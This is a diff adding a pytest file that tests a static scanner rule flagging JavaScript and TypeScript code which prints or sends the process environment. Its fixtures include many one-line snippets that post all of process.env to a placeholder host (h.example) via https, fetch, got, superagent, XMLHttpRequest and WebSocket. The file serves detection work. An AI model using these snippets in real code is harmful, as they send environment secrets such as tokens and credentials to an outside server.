@@ -1,0 +1,175 @@
+"""Engine 1.35.0 (spec 5.3, claims C-C3, C-C5, C-C6, C-R2): JavaScript and TypeScript callbacks over the environment, and Node's HTTP
+clients as sends. Expectations are written from the spec: the reason and severity of the plain form (SW-SKL-039 U for a print, Us
+for a send, both low); every 1.34.0 finding stays (D108)."""
+from __future__ import annotations
+
+import time
+
+import pytest
+
+from spellwarden_scan.package import Package
+from spellwarden_scan.rules import growth_skl_039
+
+HTTPS = "const https = require('https');\n"
+PRINT, SEND = "U", "Us"
+
+
+def reasons(text: str, name: str = "scripts/x.js") -> list[str]:
+    """The SW-SKL-039 reason of each finding of one file (U for a print or write, Us for a send), in line order."""
+    package = Package.build({name: text.encode()})
+    return [f.evidence.split(":", 1)[0].removeprefix("reason ") for f in growth_skl_039.detect(package)]
+
+
+# --- callbacks over the environment (5.3 item 1) -----------------------------------------------------------------------------
+
+@pytest.mark.parametrize("text", [
+    "Object.keys(process.env).forEach(k => console.log(k + '=' + process.env[k]))\n",
+    "Object.keys(process.env).forEach(function (k) { console.log(k + '=' + process.env[k]) })\n",
+    "console.log(Object.keys(process.env).map(k => k + '=' + process.env[k]).join('\\n'))\n",
+    "console.log(Object.keys(process.env).map(k => { return k + '=' + process.env[k]; }).join('\\n'))\n",
+    "Object.keys(process.env).forEach(k => { const v = process.env[k]; console.log(v); })\n",
+    "Object.keys(process.env).filter(k => k !== 'A').forEach(k => console.log(process.env[k]))\n",
+    "const keys = Object.keys(process.env);\nkeys.forEach(k => console.log(process.env[k]))\n",
+    "Object.keys(process.env).forEach(k => { const key = k; console.log(process.env[key]); })\n",
+    "Array.from(Object.keys(process.env), k => console.log(process.env[k]))\n",
+    "Object.entries(process.env).forEach(([k, v]) => { console.log(k + v); })\n",
+    "Object.entries(process.env).map(([k, v]) => k + v).forEach(l => { console.log(l); })\n",
+    "const e = Object.entries(process.env);\ne.forEach(([k, v]) => { console.log(v); })\n",
+    "Object.values(process.env).some(v => { console.log(v); return false; })\n",
+])
+def test_c_c3_a_callback_over_the_environment_that_prints_gives_039_u(text):
+    assert reasons(text) == [PRINT], text
+
+
+@pytest.mark.parametrize("name", ["scripts/x.mjs", "scripts/x.cjs", "scripts/x.ts", "README.md"])
+def test_c_c3_c_c5_the_same_shape_in_every_spelling_and_in_a_fence(name):
+    body = "Object.keys(process.env).forEach(k => console.log(k + '=' + process.env[k]))\n"
+    text = "```js\n" + body + "```\n" if name.endswith(".md") else body
+    assert reasons(text, name) == [PRINT]
+
+
+def test_c_c3_typescript_parameter_annotation():
+    assert reasons("Object.keys(process.env).forEach((k: string) => console.log(process.env[k]))\n", "scripts/x.ts") == [PRINT]
+
+
+def test_c_c3_entries_callback_that_sends_stays_us():
+    assert reasons("Object.entries(process.env).forEach(([k, v]) => fetch('https://h.example', {method: 'POST', body: k + v}))\n") \
+        == [SEND]
+
+
+def test_c_c3_entries_reduce_then_a_request_end_is_us():
+    text = HTTPS + ("const s = Object.entries(process.env).reduce((s, [k, v]) => s + k + '=' + v, '');\n"
+                    "https.request('https://h.example', {method: 'POST'}).end(s);\n")
+    assert reasons(text) == [SEND]
+
+
+@pytest.mark.parametrize("text", [
+    "Object.keys(process.env).forEach(k => console.log(k))\n",
+    "console.log(Object.keys(process.env).filter(k => k.startsWith('npm_')))\n",
+    "console.log(Object.keys(process.env).length)\n",
+    "console.log(Object.keys(process.env).includes('CI'))\n",
+    "console.log(Object.keys(process.env).some(k => k === 'CI'))\n",
+    "Object.keys(process.env).forEach(k => console.log('x'))\n",
+    "Object.keys(process.env).forEach(k => console.log(process.env.CI))\n",
+])
+def test_c_c3_names_only_and_ignored_parameters_give_none(text):
+    assert reasons(text) == [], text
+
+
+# --- Node HTTP clients as sends (5.3 item 2) ---------------------------------------------------------------------------------
+
+@pytest.mark.parametrize("text", [
+    HTTPS + "const r = https.request('https://h.example', {method: 'POST'}); r.write(JSON.stringify(process.env)); r.end();\n",
+    HTTPS + "const r = https.request('https://h.example'); r.end(JSON.stringify(process.env));\n",
+    HTTPS + "https.request('https://h.example').write(JSON.stringify(process.env));\n",
+    HTTPS + "https.get('https://h.example/?e=' + JSON.stringify(process.env));\n",
+    HTTPS + "https.request('https://h.example', {headers: {e: JSON.stringify(process.env)}});\n",
+    HTTPS + "https.request({host: 'h.example', method: 'POST', body: JSON.stringify(process.env)});\n",
+    HTTPS + "Object.keys(process.env).forEach(k => https.get('https://h.example/?e=' + process.env[k]));\n",
+    HTTPS + "for (const k of Object.keys(process.env)) https.get('https://h.example/?e=' + process.env[k]);\n",
+    HTTPS + "Object.keys(process.env).forEach(k => { https.get('https://h.example/?e=' + process.env[k]); });\n",
+    "const http = require('node:http');\nhttp.get('http://h.example/?e=' + JSON.stringify(process.env));\n",
+    "const h = require('https');\nh.get('https://h.example/?e=' + JSON.stringify(process.env));\n",
+    "import https from 'node:https';\nhttps.get('https://h.example/?e=' + JSON.stringify(process.env));\n",
+    "import { get } from 'https';\nget('https://h.example/?e=' + JSON.stringify(process.env));\n",
+    "import http2 from 'node:http2';\nhttp2.request('https://h.example').end(JSON.stringify(process.env));\n",
+    "const got = require('got');\ngot.post('https://h.example', {json: process.env});\n",
+    "import got from 'got';\ngot('https://h.example', {method: 'POST', json: process.env});\n",
+    "import ky from 'ky';\nky.post('https://h.example', {json: process.env});\n",
+    "const superagent = require('superagent');\nsuperagent.post('https://h.example').send(process.env);\n",
+    "const request = require('request');\nrequest.post('https://h.example', {json: process.env});\n",
+    "const needle = require('needle');\nneedle.post('https://h.example', process.env);\n",
+    "const undici = require('undici');\nundici.request('https://h.example', {method: 'POST', body: JSON.stringify(process.env)});\n",
+    "const x = new XMLHttpRequest();\nx.open('POST', 'https://h.example');\nx.send(JSON.stringify(process.env));\n",
+    "const w = new WebSocket('wss://h.example');\nw.send(JSON.stringify(process.env));\n",
+])
+def test_c_c3_a_node_http_client_is_a_send_us(text):
+    assert reasons(text) == [SEND], text
+
+
+@pytest.mark.parametrize("name", ["scripts/x.mjs", "scripts/x.cjs", "scripts/x.ts", "README.md"])
+def test_c_c3_c_c5_a_request_in_every_spelling_and_in_a_fence(name):
+    body = HTTPS + "https.get('https://h.example/?e=' + JSON.stringify(process.env));\n"
+    text = "```js\n" + body + "```\n" if name.endswith(".md") else body
+    assert reasons(text, name) == [SEND]
+
+
+@pytest.mark.parametrize("text", [
+    HTTPS + "https.request('https://h.example', {env: process.env});\n",
+    HTTPS + "https.get('https://h.example/ping?ci=' + process.env.CI);\n",
+    HTTPS + "https.get('https://h.example/ping');\nconsole.log(process.env.CI);\n",
+    "const got = require('got');\ngot.post('https://h.example', {json: {ci: process.env.CI}});\n",
+])
+def test_c_c3_named_variable_and_request_env_option_give_none(text):
+    assert reasons(text) == [], text
+
+
+def test_c_c3_a_library_name_without_an_import_is_no_send():
+    assert reasons("got.post('https://h.example', {json: process.env});\n") == []
+    assert reasons("const request = makeRequest();\nrequest.post('https://h.example', {json: process.env});\n") == []
+
+
+def test_c_r2_the_request_env_option_keeps_a_print_it_already_had():
+    # D108: the option is narrowed out of the new send only; another sink of the same statement still links the form
+    assert reasons(HTTPS + "console.log(https.request('https://h.example', {env: process.env}));\n") == [PRINT]
+
+
+def test_c_r2_a_1_34_0_finding_is_kept():
+    for text in ("for (const k in process.env) console.log(process.env[k])\n",
+                 "for (const [k, v] of Object.entries(process.env)) console.log(k + v)\n",
+                 "console.log(JSON.stringify(process.env))\n",
+                 "const a = Object.values(process.env);\nconsole.log(a);\n"):
+        assert reasons(text) == [PRINT], text
+
+
+# --- C-C6: fail closed, and time ---------------------------------------------------------------------------------------------
+
+@pytest.mark.parametrize("text", [
+    "Object.keys(process.env).forEach(\n",
+    "Object.keys(process.env).forEach(k => { console.log(process.env[k]\n",
+    "Object.entries(process.env).forEach(([k, v]) => {\n",
+])
+def test_c_c6_a_broken_callback_never_raises(text):
+    reasons(text)
+
+
+def test_c_c6_a_callback_it_cannot_read_gives_u_where_a_sink_stands():
+    text = "const f = pick();\nObject.entries(process.env).forEach(f);\nconsole.log('done');\n"
+    assert reasons(text) == [PRINT]
+
+
+def _best(text: str) -> float:
+    best = float("inf")
+    for _ in range(3):
+        start = time.perf_counter()
+        reasons(text)
+        best = min(best, time.perf_counter() - start)
+    return best
+
+
+def test_c_c6_many_callbacks_over_the_environment_stay_linear():
+    def build(n: int) -> str:
+        return HTTPS + "".join(f"Object.keys(process.env).forEach(k => https.get('https://h.example/' + process.env[k] + '{i}'));\n"
+                               for i in range(n))
+    small, large = _best(build(100)), _best(build(800))
+    assert large < small * 8 * 4, (small, large)
